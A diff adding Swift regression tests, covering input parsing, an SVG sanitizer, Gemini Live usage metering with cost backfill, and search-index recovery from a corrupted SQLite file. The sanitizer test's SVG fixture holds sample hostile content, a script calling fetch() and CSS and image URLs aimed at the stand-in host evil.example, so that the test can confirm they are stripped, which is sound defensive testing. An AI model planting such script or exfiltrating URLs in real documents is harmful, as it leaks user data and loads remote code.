@@ -248,5 +248,90 @@ struct FullAuditComprehensiveRegressionTests {
         #expect(MonthlyBudgetEvaluator.parseInputAmount("1,000") == 1000)
         #expect(MonthlyBudgetEvaluator.parseInputAmount("1,250.50") == 1250.5)
         #expect(MonthlyBudgetEvaluator.parseInputAmount("12,5") == 12.5)
+        #expect(MonthlyBudgetEvaluator.parseInputAmount("-50") == 0)
+    }
+
+    // MARK: - Incremental Diff Audit Regressions
+
+    @Test("SVG sanitizer blocks CSS image-set exfiltration, handles void tags inside foreignObject, and preserves CSS < comparisons")
+    func svgSanitizerHandlesImageSetVoidTagsAndCSSComparisons() {
+        let svg = """
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">
+          <style>@media (width &lt; 600px) { .box { fill: #22aa55; background-image: image-set("https://evil.example/a.png" 1x); } }</style>
+          <script>const x = "&lt;/script&gt;"; const y = "</div>"; fetch("https://evil.example/js");</script>
+          <foreignObject x="0" y="0" width="50" height="50"><div>Line 1<br><img src="https://evil.example/i.png">Line 2</div></foreignObject>
+          <rect class="box" x="10" y="10" width="80" height="80"/>
+        </svg>
+        """
+        let clean = ArtifactDocumentBuilder.sanitizedSVG(svg)
+        #expect(!clean.contains("evil.example"))
+        #expect(!clean.contains("image-set("))
+        #expect(clean.contains("width &lt; 600px"))
+        #expect(clean.contains("<rect class=\"box\""))
+    }
+
+    @Test("Gemini Live trailing usageMetadata, TEXT modality breakdown, and native-audio preset backfill accurately")
+    func geminiLiveTrailingUsageAndPresetBackfill() throws {
+        let container = try makeInMemoryContainer()
+        let context = container.mainContext
+        let modelID = "gemini-2.5-flash-native-audio-preview-12-2025"
+        let provider = ProviderConfig(
+            name: "Gemini",
+            protocolType: .gemini,
+            baseURL: "https://generativelanguage.googleapis.com/v1beta",
+            models: [ModelSpec(id: modelID)]
+        )
+        context.insert(provider)
+        try context.save()
+
+        let session = LiveVoiceSession()
+        session.configureStandaloneMetering(provider: provider, modelID: modelID, conversationID: UUID())
+        // Turn 1: turnComplete arrives BEFORE trailing usageMetadata frame, with TEXT-only prompt details
+        session.receive(["turnComplete": true])
+        session.recordGeminiUsage([
+            "promptTokenCount": 400,
+            "responseTokenCount": 120,
+            "promptTokensDetails": [["modality": "TEXT", "tokenCount": 400]],
+            "responseTokensDetails": [["modality": "AUDIO", "tokenCount": 120]]
+        ])
+
+        let record = try #require(try context.fetch(FetchDescriptor<RequestRecord>()).first)
+        #expect(record.status == .succeeded)
+        #expect(record.practiceMeter?.audioInput == 0)
+        #expect(record.practiceMeter?.audioOutput == 120)
+
+        let preset = try #require(ModelPricingCatalog.match(modelID: modelID, baseURL: provider.baseURL))
+        #expect(preset.id == "gemini-2.5-flash-native-audio")
+        var spec = ModelSpec(id: modelID)
+        ModelPricingCatalog.apply(preset, to: &spec)
+        let backfilled = RequestLedger.backfillUnpricedRecords(
+            in: [record],
+            providerID: provider.id,
+            modelID: modelID,
+            spec: spec
+        )
+        #expect(backfilled == 1)
+        // 400 text input * $0.50/M + 120 audio output * $12.00/M = $0.0002 + $0.00144 = $0.00164
+        #expect(abs((record.estimatedCost ?? 0) - 0.00164) < 1e-9)
+    }
+
+    @Test("FullTextSearchIndex recovers from corrupted SQLite header without double-free")
+    func fullTextSearchIndexRecoversFromCorruptedFile() async throws {
+        let dir = FileManager.default.temporaryDirectory.appendingPathComponent("audit-fts-\(UUID().uuidString)", isDirectory: true)
+        try FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let dbURL = dir.appendingPathComponent("search.sqlite")
+        try Data("corrupted-not-a-sqlite-database-header-payload".utf8).write(to: dbURL)
+
+        let index = FullTextSearchIndex(databaseURL: dbURL)
+        let prepared = try PreparedBook(BookManuscript(title: "测试卷", chapters: [BookChapter(title: "一", text: "恢复正常检索")]))
+        try await index.storeRAGVolume(
+            volumeID: prepared.id,
+            title: prepared.title,
+            contentHash: "h1",
+            chunks: [RAGStoredChunk(chunkID: "c1", volumeID: prepared.id, documentTitle: "测试卷", sectionIndex: 0, sectionTitle: "一", utf16Offset: 0, rawText: "恢复正常检索")]
+        )
+        let stats = await index.stats()
+        #expect(stats.ragVolumeCount == 1)
     }
 }
